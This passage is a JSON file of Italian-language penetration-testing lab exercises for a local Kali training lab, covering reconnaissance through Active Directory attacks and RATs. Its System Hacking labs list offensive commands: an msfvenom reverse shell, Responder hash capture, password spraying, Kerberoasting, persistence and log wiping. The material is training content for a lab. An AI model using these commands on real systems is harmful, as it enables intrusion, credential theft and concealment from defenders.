@@ -1,0 +1,2301 @@
+[
+ {
+  "id": 0,
+  "mod": "Footprinting",
+  "title": "Lab 1 — Advanced Google Hacking",
+  "obj": "Trovare informazioni esposte con Google dork.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "Browser"
+  ],
+  "target": "dominio di test tuo",
+  "setup": "Dalla shell del Kali del lab (.\\lab.ps1 attack) verso un dominio/target TUO o di test. Vedi Setup Lab.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Documenti indicizzati del dominio.",
+    "cmd": "site:target.com filetype:pdf",
+    "out": "~18 risultati PDF indicizzati"
+   },
+   {
+    "t": "Pannelli di login esposti.",
+    "cmd": "intitle:\"login\" site:target.com",
+    "out": "/admin/login, /portal/login"
+   },
+   {
+    "t": "Directory listing aperte.",
+    "cmd": "intitle:\"index of\" site:target.com",
+    "out": "indici di cartelle esposte"
+   }
+  ]
+ },
+ {
+  "id": 1,
+  "mod": "Footprinting",
+  "title": "Lab 2 — Netcraft & DNSDumpster",
+  "obj": "Mappare domini, sottodomini e host.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "Netcraft",
+   "DNSDumpster"
+  ],
+  "target": "dominio di test tuo",
+  "setup": "Servizi web online (netcraft.com, dnsdumpster.com). Usa un dominio tuo.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Site report su Netcraft (tech, hosting, IP history).",
+    "cmd": "",
+    "out": "Netcraft: Apache, nginx front, IP history, hosting provider"
+   },
+   {
+    "t": "DNSDumpster: sottodomini e mappa DNS.",
+    "cmd": "",
+    "out": "www, mail, vpn, dev.target.com + record MX/NS"
+   }
+  ]
+ },
+ {
+  "id": 2,
+  "mod": "Footprinting",
+  "title": "Lab 3 — Sherlock (social recon)",
+  "obj": "Trovare uno username sui social network.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "Sherlock"
+  ],
+  "target": "uno username pubblico",
+  "setup": "Dalla shell del Kali del lab (.\\lab.ps1 attack) verso un dominio/target TUO o di test. Vedi Setup Lab.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Cerca lo username su molti social.",
+    "cmd": "sherlock johndoe",
+    "out": "[+] GitHub, Twitter, Instagram, Reddit trovati"
+   }
+  ]
+ },
+ {
+  "id": 3,
+  "mod": "Footprinting",
+  "title": "Lab 4 — Whois lookup",
+  "obj": "Dati di registrazione del dominio.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "whois"
+  ],
+  "target": "dominio di test tuo",
+  "setup": "Dalla shell del Kali del lab (.\\lab.ps1 attack) verso un dominio/target TUO o di test. Vedi Setup Lab.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Whois del dominio.",
+    "cmd": "whois target.com",
+    "out": "Registrar, Created 2011-04-02, NS ns1/ns2.target.com"
+   }
+  ]
+ },
+ {
+  "id": 4,
+  "mod": "Footprinting",
+  "title": "Lab 5 — DNS info con nslookup",
+  "obj": "Interrogare i record DNS.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "nslookup"
+  ],
+  "target": "dominio di test tuo",
+  "setup": "Dalla shell del Kali del lab (.\\lab.ps1 attack) verso un dominio/target TUO o di test. Vedi Setup Lab.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Mail server.",
+    "cmd": "nslookup -type=mx target.com",
+    "out": "MX 10 mail.target.com"
+   },
+   {
+    "t": "Name server.",
+    "cmd": "nslookup -type=ns target.com",
+    "out": "ns1.target.com, ns2.target.com"
+   },
+   {
+    "t": "Tutti i record.",
+    "cmd": "nslookup -type=any target.com",
+    "out": "A, MX, NS, TXT (SPF)"
+   }
+  ]
+ },
+ {
+  "id": 5,
+  "mod": "Footprinting",
+  "title": "Lab 6 — Network tracerouting",
+  "obj": "Mappare il percorso di rete verso il target.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "tracert",
+   "traceroute"
+  ],
+  "target": "host di test",
+  "setup": "Dalla shell del Kali del lab (.\\lab.ps1 attack) verso un dominio/target TUO o di test. Vedi Setup Lab.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Windows.",
+    "cmd": "tracert target.com",
+    "out": "hop 1 gateway ... hop 8 target"
+   },
+   {
+    "t": "Linux.",
+    "cmd": "traceroute target.com",
+    "out": "1 192.168.1.1 ... 8 target.com"
+   }
+  ]
+ },
+ {
+  "id": 6,
+  "mod": "Footprinting",
+  "title": "Lab 7 — Email tracing (eMailTrackerPro)",
+  "obj": "Analizzare gli header di un'email per origine/geo.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "eMailTrackerPro"
+  ],
+  "target": "email di test tua",
+  "setup": "Richiede una VM vera: usa Vagrant/VirtualBox o GOAD (vedi Setup Lab). Non riproducibile in container.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Importa gli header dell'email.",
+    "cmd": "",
+    "out": "Received: from ... origine IP 203.0.113.9"
+   },
+   {
+    "t": "Traccia IP e geolocalizzazione.",
+    "cmd": "",
+    "out": "Origine stimata: citta/paese del server mittente"
+   }
+  ]
+ },
+ {
+  "id": 7,
+  "mod": "Footprinting",
+  "title": "Lab 8 — Recon-ng",
+  "obj": "Footprinting automatizzato con framework OSINT.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "Recon-ng"
+  ],
+  "target": "dominio di test tuo",
+  "setup": "Dalla shell del Kali del lab (.\\lab.ps1 attack) verso un dominio/target TUO o di test. Vedi Setup Lab.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Avvia e crea un workspace.",
+    "cmd": "recon-ng; workspaces create target",
+    "out": "[recon-ng][target]"
+   },
+   {
+    "t": "Carica un modulo di enumerazione host.",
+    "cmd": "modules load recon/domains-hosts/hackertarget",
+    "out": "module loaded"
+   },
+   {
+    "t": "Imposta il dominio ed esegui.",
+    "cmd": "options set SOURCE target.com; run",
+    "out": "host trovati: www, mail, dev ..."
+   }
+  ]
+ },
+ {
+  "id": 8,
+  "mod": "Footprinting",
+  "title": "Lab 9 — Footprinting con ShellGPT (AI)",
+  "obj": "Usare l'AI per generare comandi di recon e verificarli.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "ShellGPT"
+  ],
+  "target": "dominio di test tuo",
+  "setup": "Dalla shell del Kali del lab (.\\lab.ps1 attack) verso un dominio/target TUO o di test. Vedi Setup Lab.",
+  "ai": true,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Chiedi all'AI un comando di recon.",
+    "cmd": "sgpt \"nmap-free recon of target.com: subdomains and emails\"",
+    "out": "Suggerisce theHarvester/amass..."
+   },
+   {
+    "t": "VERIFICA l'output prima di eseguirlo.",
+    "cmd": "",
+    "out": "Controlla scope e correttezza: l'AI può allucinare."
+   }
+  ]
+ },
+ {
+  "id": 9,
+  "mod": "Scanning",
+  "title": "Lab 1 — Host Discovery (Nmap)",
+  "obj": "Trovare host attivi senza scansionare le porte.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "Nmap"
+  ],
+  "target": "metasploitable / rete cehlab",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": false,
+  "services": [
+   "metasploitable"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Ping sweep della /24.",
+    "cmd": "nmap -sn 10.10.10.0/24",
+    "out": "Host up: 10.10.10.5, 10.10.10.12"
+   },
+   {
+    "t": "ARP discovery su LAN.",
+    "cmd": "nmap -PR -sn 10.10.10.0/24",
+    "out": "MAC + vendor per host attivo"
+   }
+  ]
+ },
+ {
+  "id": 10,
+  "mod": "Scanning",
+  "title": "Lab 2 — Scanning techniques (Nmap)",
+  "obj": "Applicare SYN/UDP/connect scan.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "Nmap"
+  ],
+  "target": "metasploitable",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": false,
+  "services": [
+   "metasploitable"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "SYN stealth scan.",
+    "cmd": "nmap -sS metasploitable",
+    "out": "21,22,445 open"
+   },
+   {
+    "t": "UDP scan dei servizi comuni.",
+    "cmd": "nmap -sU --top-ports 20 metasploitable",
+    "out": "53,161 open|filtered"
+   },
+   {
+    "t": "Versioni servizi.",
+    "cmd": "nmap -sV metasploitable",
+    "out": "vsftpd 2.3.4, Apache 2.2.8"
+   }
+  ]
+ },
+ {
+  "id": 11,
+  "mod": "Scanning",
+  "title": "Lab 3 — OS Discovery con NSE",
+  "obj": "Identificare l'OS con fingerprinting e script.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "Nmap NSE"
+  ],
+  "target": "metasploitable",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": false,
+  "services": [
+   "metasploitable"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "OS detection.",
+    "cmd": "nmap -O metasploitable",
+    "out": "Running: Linux 2.6.X"
+   },
+   {
+    "t": "Script smb-os-discovery.",
+    "cmd": "nmap -p445 --script smb-os-discovery metasploitable",
+    "out": "OS: Unix (Samba 3.0.20)"
+   }
+  ]
+ },
+ {
+  "id": 12,
+  "mod": "Scanning",
+  "title": "Lab 4 — Scan beyond IDS/Firewall",
+  "obj": "Tecniche di evasione per aggirare filtri.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "Nmap"
+  ],
+  "target": "metasploitable",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": false,
+  "services": [
+   "metasploitable"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Frammentazione dei pacchetti.",
+    "cmd": "nmap -f metasploitable",
+    "out": "scan con frammenti per eludere IDS semplici"
+   },
+   {
+    "t": "Scan con esche (decoy).",
+    "cmd": "nmap -D RND:5 metasploitable",
+    "out": "sorgente mascherata tra 5 decoy"
+   },
+   {
+    "t": "Source port spoofing.",
+    "cmd": "nmap -g 53 metasploitable",
+    "out": "pacchetti da porta 53 (spesso consentita)"
+   }
+  ]
+ },
+ {
+  "id": 13,
+  "mod": "Scanning",
+  "title": "Lab 5 — Scan con Metasploit",
+  "obj": "Usare i moduli ausiliari di scan.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "Metasploit"
+  ],
+  "target": "metasploitable",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": false,
+  "services": [
+   "metasploitable"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Avvia msfconsole.",
+    "cmd": "msfconsole -q",
+    "out": "msf6 >"
+   },
+   {
+    "t": "Port scan TCP.",
+    "cmd": "use auxiliary/scanner/portscan/tcp; set RHOSTS metasploitable; run",
+    "out": "21,22,445 open"
+   },
+   {
+    "t": "SMB version.",
+    "cmd": "use auxiliary/scanner/smb/smb_version; run",
+    "out": "Samba 3.0.20"
+   }
+  ]
+ },
+ {
+  "id": 14,
+  "mod": "Scanning",
+  "title": "Lab 6 — Scanning con ShellGPT (AI)",
+  "obj": "Generare comandi di scan con l'AI e validarli.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "ShellGPT"
+  ],
+  "target": "metasploitable",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": true,
+  "services": [
+   "metasploitable"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Chiedi un comando di scan.",
+    "cmd": "sgpt \"nmap command for stealth scan + service version of metasploitable\"",
+    "out": "nmap -sS -sV metasploitable"
+   },
+   {
+    "t": "Esegui dopo verifica.",
+    "cmd": "nmap -sS -sV metasploitable",
+    "out": "porte/servizi"
+   }
+  ]
+ },
+ {
+  "id": 15,
+  "mod": "Enumeration",
+  "title": "Lab 1 — NetBIOS enumeration",
+  "obj": "Enumerare nomi e condivisioni NetBIOS.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "nbtstat",
+   "net"
+  ],
+  "target": "host Windows del lab",
+  "setup": "Richiede una VM vera: usa Vagrant/VirtualBox o GOAD (vedi Setup Lab). Non riproducibile in container.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Name table remota.",
+    "cmd": "nbtstat -A 10.10.10.5",
+    "out": "WORKGROUP <00> GROUP, HOST <20> File Server"
+   },
+   {
+    "t": "Lista condivisioni.",
+    "cmd": "net view \\\\10.10.10.5",
+    "out": "Share: C$, ADMIN$, Users"
+   }
+  ]
+ },
+ {
+  "id": 16,
+  "mod": "Enumeration",
+  "title": "Lab 2 — SNMP (SnmpWalk)",
+  "obj": "Enumerare l'MIB SNMP.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "SnmpWalk",
+   "onesixtyone"
+  ],
+  "target": "snmptarget",
+  "setup": ".\\lab.ps1 full    (avvia anche SNMP, DNS/AXFR, Log4Shell, OpenVAS)\n.\\lab.ps1 attack  (shell nel Kali)",
+  "ai": false,
+  "services": [
+   "snmptarget"
+  ],
+  "profiles": [
+   "full"
+  ],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Trova la community con onesixtyone.",
+    "cmd": "onesixtyone snmptarget public",
+    "out": "snmptarget [public] Linux ..."
+   },
+   {
+    "t": "Walk dell'MIB con community public.",
+    "cmd": "snmpwalk -v2c -c public snmptarget",
+    "out": "sysDescr.0 = Linux; sysName, processi, interfacce"
+   }
+  ]
+ },
+ {
+  "id": 17,
+  "mod": "Enumeration",
+  "title": "Lab 3 — LDAP enumeration",
+  "obj": "Enumerare la directory Active Directory via LDAP.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "ldapsearch",
+   "crackmapexec"
+  ],
+  "target": "samba-dc (dc.cehlab.local)",
+  "setup": ".\\lab.ps1 ad      (avvia il Domain Controller Samba, account vulnerabili pronti)\n.\\lab.ps1 attack  (shell nel Kali)",
+  "ai": false,
+  "services": [
+   "samba-dc"
+  ],
+  "profiles": [
+   "ad"
+  ],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Enumera gli utenti via LDAP (bind con un utente).",
+    "cmd": "ldapsearch -x -H ldap://dc -D 'jdoe@cehlab.local' -w Welcome1 -b 'dc=cehlab,dc=local' '(objectClass=user)' sAMAccountName",
+    "out": "svc_backup, svc_mssql, jdoe, administrator"
+   },
+   {
+    "t": "Enumera utenti con netexec.",
+    "cmd": "nxc smb dc -u jdoe -p Welcome1 --users",
+    "out": "administrator, svc_backup, svc_mssql, jdoe, krbtgt"
+   }
+  ]
+ },
+ {
+  "id": 18,
+  "mod": "Enumeration",
+  "title": "Lab 4 — NFS (showmount/NSE)",
+  "obj": "Enumerare esportazioni NFS e RPC.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "showmount",
+   "nmap"
+  ],
+  "target": "metasploitable",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": false,
+  "services": [
+   "metasploitable"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Esportazioni NFS.",
+    "cmd": "showmount -e metasploitable",
+    "out": "/ * (esportazione world-readable)"
+   },
+   {
+    "t": "Scan NFS/RPC con NSE.",
+    "cmd": "nmap --script nfs-showmount,rpcinfo metasploitable",
+    "out": "portmapper, nfs, mountd esposti"
+   }
+  ]
+ },
+ {
+  "id": 19,
+  "mod": "Enumeration",
+  "title": "Lab 5 — DNS Zone Transfer",
+  "obj": "Tentare un trasferimento di zona.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "dig"
+  ],
+  "target": "dns (zona cehlab.local)",
+  "setup": ".\\lab.ps1 full    (avvia anche SNMP, DNS/AXFR, Log4Shell, OpenVAS)\n.\\lab.ps1 attack  (shell nel Kali)",
+  "ai": false,
+  "services": [
+   "dns"
+  ],
+  "profiles": [
+   "full"
+  ],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "AXFR verso il name server del lab.",
+    "cmd": "dig axfr cehlab.local @dns",
+    "out": "ns1, www, mail, vpn, dev, intranet, fileserver, dc01 -> tutti i record interni"
+   }
+  ]
+ },
+ {
+  "id": 20,
+  "mod": "Enumeration",
+  "title": "Lab 6 — SMTP (Nmap)",
+  "obj": "Enumerare utenti validi via SMTP.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "Nmap"
+  ],
+  "target": "metasploitable (SMTP)",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": false,
+  "services": [
+   "metasploitable"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Enumera utenti.",
+    "cmd": "nmap -p25 --script smtp-enum-users metasploitable",
+    "out": "root, admin, user"
+   },
+   {
+    "t": "Comandi SMTP supportati.",
+    "cmd": "nmap -p25 --script smtp-commands metasploitable",
+    "out": "VRFY, EXPN abilitati"
+   }
+  ]
+ },
+ {
+  "id": 21,
+  "mod": "Enumeration",
+  "title": "Lab 7 — Global Network Inventory",
+  "obj": "Inventario asset di rete.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "Global Network Inventory"
+  ],
+  "target": "rete del lab",
+  "setup": "Richiede una VM vera: usa Vagrant/VirtualBox o GOAD (vedi Setup Lab). Non riproducibile in container.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Scan autenticato della rete.",
+    "cmd": "",
+    "out": "HW/SW, servizi, utenti per host"
+   }
+  ]
+ },
+ {
+  "id": 22,
+  "mod": "Enumeration",
+  "title": "Lab 8 — Enumeration con ShellGPT (AI)",
+  "obj": "Comandi di enumerazione generati dall'AI.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "ShellGPT"
+  ],
+  "target": "metasploitable",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": true,
+  "services": [
+   "metasploitable"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Chiedi comando SMB enum.",
+    "cmd": "sgpt \"enumerate SMB shares and users on metasploitable\"",
+    "out": "enum4linux -a metasploitable"
+   },
+   {
+    "t": "Esegui dopo verifica.",
+    "cmd": "enum4linux -a metasploitable",
+    "out": "shares/users"
+   }
+  ]
+ },
+ {
+  "id": 23,
+  "mod": "Vulnerability Analysis",
+  "title": "Lab 1 — Ricerca su CWE",
+  "obj": "Studiare i tipi di debolezza.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "Browser"
+  ],
+  "target": "cwe.mitre.org",
+  "setup": "Sito online cwe.mitre.org. Nessun container.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Cerca la weakness.",
+    "cmd": "",
+    "out": "CWE-79 Improper Neutralization of Input (XSS): descrizione, esempi, mitigazioni"
+   }
+  ]
+ },
+ {
+  "id": 24,
+  "mod": "Vulnerability Analysis",
+  "title": "Lab 2 — Vulnerability scan (OpenVAS)",
+  "obj": "Scansione di vulnerabilità di un target.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "OpenVAS"
+  ],
+  "target": "metasploitable (via OpenVAS)",
+  "setup": ".\\lab.ps1 full    (avvia anche SNMP, DNS/AXFR, Log4Shell, OpenVAS)\n.\\lab.ps1 attack  (shell nel Kali)\nUI: https://localhost:9392 (admin/admin). NB: il primo avvio sincronizza i feed (lungo).",
+  "ai": false,
+  "services": [
+   "metasploitable",
+   "openvas"
+  ],
+  "profiles": [
+   "scan"
+  ],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Avvia una scansione 'Full and fast'.",
+    "cmd": "",
+    "out": "Task avviato su metasploitable"
+   },
+   {
+    "t": "Leggi il report.",
+    "cmd": "",
+    "out": "High: vsftpd backdoor, Samba usermap_script (CVE-2007-2447)"
+   }
+  ]
+ },
+ {
+  "id": 25,
+  "mod": "Vulnerability Analysis",
+  "title": "Lab 3 — Vuln analysis con ShellGPT (AI)",
+  "obj": "Triage dei risultati con l'AI.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "ShellGPT"
+  ],
+  "target": "report di scan",
+  "setup": "Dalla shell del Kali del lab (.\\lab.ps1 attack) verso un dominio/target TUO o di test. Vedi Setup Lab.",
+  "ai": true,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Chiedi di prioritizzare i finding.",
+    "cmd": "sgpt \"rank these CVEs by exploitability: ...\"",
+    "out": "Ordina per CVSS/exploit disponibile"
+   },
+   {
+    "t": "Verifica manualmente.",
+    "cmd": "",
+    "out": "Conferma su NVD: l'AI può sbagliare la severità."
+   }
+  ]
+ },
+ {
+  "id": 26,
+  "mod": "System Hacking",
+  "title": "Lab 1 — Gain access (Responder/Reverse shell/BoF)",
+  "obj": "Ottenere accesso al sistema.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "Responder",
+   "msfvenom",
+   "hashcat"
+  ],
+  "target": "host Windows/Linux del lab",
+  "setup": "Richiede una VM vera: usa Vagrant/VirtualBox o GOAD (vedi Setup Lab). Non riproducibile in container.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Task1: avvelena LLMNR/NBT-NS e cattura hash.",
+    "cmd": "responder -I eth0",
+    "out": "[SMB] NTLMv2 hash di victim catturato"
+   },
+   {
+    "t": "Cracka l'hash NetNTLMv2.",
+    "cmd": "hashcat -m 5600 hash.txt rockyou.txt",
+    "out": "...:Password123"
+   },
+   {
+    "t": "Task2: genera una reverse shell.",
+    "cmd": "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.10.9 LPORT=4444 -f exe -o s.exe",
+    "out": "payload s.exe generato"
+   },
+   {
+    "t": "Task3: buffer overflow -> sovrascrivi EIP.",
+    "cmd": "",
+    "out": "EIP controllato, shellcode eseguito, shell ottenuta"
+   }
+  ]
+ },
+ {
+  "id": 27,
+  "mod": "System Hacking",
+  "title": "Lab 2 — Priv esc: UAC bypass & Sticky Keys",
+  "obj": "Scalare i privilegi su Windows.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "cmd",
+   "registry"
+  ],
+  "target": "host Windows del lab",
+  "setup": "Richiede una VM vera: usa Vagrant/VirtualBox o GOAD (vedi Setup Lab). Non riproducibile in container.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Bypass UAC via fodhelper.",
+    "cmd": "",
+    "out": "Comando eseguito come admin senza prompt"
+   },
+   {
+    "t": "Sticky Keys: sostituisci sethc.exe.",
+    "cmd": "copy cmd.exe sethc.exe",
+    "out": "Shift x5 dal login -> shell SYSTEM"
+   }
+  ]
+ },
+ {
+  "id": 28,
+  "mod": "System Hacking",
+  "title": "Lab 3 — Surveillance & persistence",
+  "obj": "Monitorare l'utente e mantenere accesso.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "Spyrix",
+   "registry"
+  ],
+  "target": "host Windows del lab",
+  "setup": "Richiede una VM vera: usa Vagrant/VirtualBox o GOAD (vedi Setup Lab). Non riproducibile in container.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Task1: installa il keylogger Spyrix.",
+    "cmd": "",
+    "out": "Registra tasti, screenshot, clipboard"
+   },
+   {
+    "t": "Task2: persistenza via Run key.",
+    "cmd": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Svc /d C:\\s.exe",
+    "out": "Avvio a ogni logon"
+   }
+  ]
+ },
+ {
+  "id": 29,
+  "mod": "System Hacking",
+  "title": "Lab 4 — Clear logs (Windows & Linux)",
+  "obj": "Coprire le tracce.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "wevtutil",
+   "bash"
+  ],
+  "target": "host Windows e Linux del lab",
+  "setup": "Richiede una VM vera: usa Vagrant/VirtualBox o GOAD (vedi Setup Lab). Non riproducibile in container.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Task1: cancella i log Windows.",
+    "cmd": "wevtutil cl Security",
+    "out": "Log Security svuotato"
+   },
+   {
+    "t": "Task2: azzera i log Linux.",
+    "cmd": "echo > /var/log/auth.log; history -c",
+    "out": "auth.log e history svuotati"
+   }
+  ]
+ },
+ {
+  "id": 30,
+  "mod": "System Hacking",
+  "title": "Lab 5 — AD attack chain (7 task)",
+  "obj": "Compromettere un dominio Active Directory.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "Impacket",
+   "CrackMapExec",
+   "hashcat",
+   "ldapsearch"
+  ],
+  "target": "samba-dc (CEHLAB.LOCAL)",
+  "setup": ".\\lab.ps1 ad      (avvia il Domain Controller Samba, account vulnerabili pronti)\n.\\lab.ps1 attack  (shell nel Kali)",
+  "ai": false,
+  "services": [
+   "samba-dc"
+  ],
+  "profiles": [
+   "ad"
+  ],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Task1: trova il DC (Kerberos/LDAP/SMB).",
+    "cmd": "nmap -p88,389,445 dc",
+    "out": "88 kerberos, 389 ldap, 445 smb -> Domain Controller"
+   },
+   {
+    "t": "Task2: enumera gli utenti del dominio.",
+    "cmd": "printf 'svc_backup\\njdoe\\nsvc_mssql\\nadministrator\\n' > /root/users.txt; nxc smb dc -u jdoe -p Welcome1 --users",
+    "out": "administrator, svc_backup, svc_mssql, jdoe, krbtgt"
+   },
+   {
+    "t": "Task3: password spraying sul dominio.",
+    "cmd": "nxc smb dc -u /root/users.txt -p 'Summer2024!'",
+    "out": "[+] cehlab.local\\svc_backup:Summer2024!"
+   },
+   {
+    "t": "Task4: trova gli account con SPN (Kerberoastable).",
+    "cmd": "impacket-GetUserSPNs CEHLAB.LOCAL/jdoe:Welcome1 -dc-ip dc",
+    "out": "MSSQLSvc/dc.cehlab.local:1433   svc_mssql"
+   },
+   {
+    "t": "Task5: AS-REP roasting (account senza preauth).",
+    "cmd": "impacket-GetNPUsers CEHLAB.LOCAL/ -dc-ip dc -usersfile /root/users.txt -no-pass",
+    "out": "$krb5asrep$... (su DC Windows reale; il KDC Samba del lab puo' non emettere l'hash)"
+   },
+   {
+    "t": "Task6: richiedi il ticket Kerberoast.",
+    "cmd": "impacket-GetUserSPNs CEHLAB.LOCAL/jdoe:Welcome1 -dc-ip dc -request",
+    "out": "$krb5tgs$... (estrazione hash su DC Windows reale)"
+   },
+   {
+    "t": "Task7: cracka gli hash offline.",
+    "cmd": "hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt",
+    "out": "...:Summer2024!"
+   }
+  ]
+ },
+ {
+  "id": 31,
+  "mod": "System Hacking",
+  "title": "Lab 6 — System hacking con ShellGPT (AI)",
+  "obj": "Assistenza AI nel post-exploit.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "ShellGPT"
+  ],
+  "target": "host compromesso del lab",
+  "setup": "Richiede una VM vera: usa Vagrant/VirtualBox o GOAD (vedi Setup Lab). Non riproducibile in container.",
+  "ai": true,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Chiedi comandi di enumerazione locale.",
+    "cmd": "sgpt \"windows local privilege escalation enumeration commands\"",
+    "out": "whoami /priv, systeminfo, ..."
+   },
+   {
+    "t": "Verifica e adatta.",
+    "cmd": "",
+    "out": "Mai eseguire output distruttivo alla cieca."
+   }
+  ]
+ },
+ {
+  "id": 32,
+  "mod": "Malware Threats",
+  "title": "Lab 1 — RAT con njRAT",
+  "obj": "Controllo remoto della vittima (lab isolato).",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "njRAT"
+  ],
+  "target": "VM vittima isolata",
+  "setup": "SOLO VM isolata senza rete, con snapshot. Richiede una VM vera: usa Vagrant/VirtualBox o GOAD (vedi Setup Lab). Non riproducibile in container.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Crea il server/stub njRAT.",
+    "cmd": "",
+    "out": "stub.exe generato (host attaccante, porta)"
+   },
+   {
+    "t": "Esegui sulla vittima e prendi controllo.",
+    "cmd": "",
+    "out": "File manager, keylogger, webcam disponibili"
+   }
+  ]
+ },
+ {
+  "id": 33,
+  "mod": "Malware Threats",
+  "title": "Lab 2 — Virus con JPS Virus Maker",
+  "obj": "Creare un virus di test e osservarne gli effetti.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "JPS Virus Maker"
+  ],
+  "target": "VM vittima isolata",
+  "setup": "SOLO VM isolata con snapshot. Richiede una VM vera: usa Vagrant/VirtualBox o GOAD (vedi Setup Lab). Non riproducibile in container.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
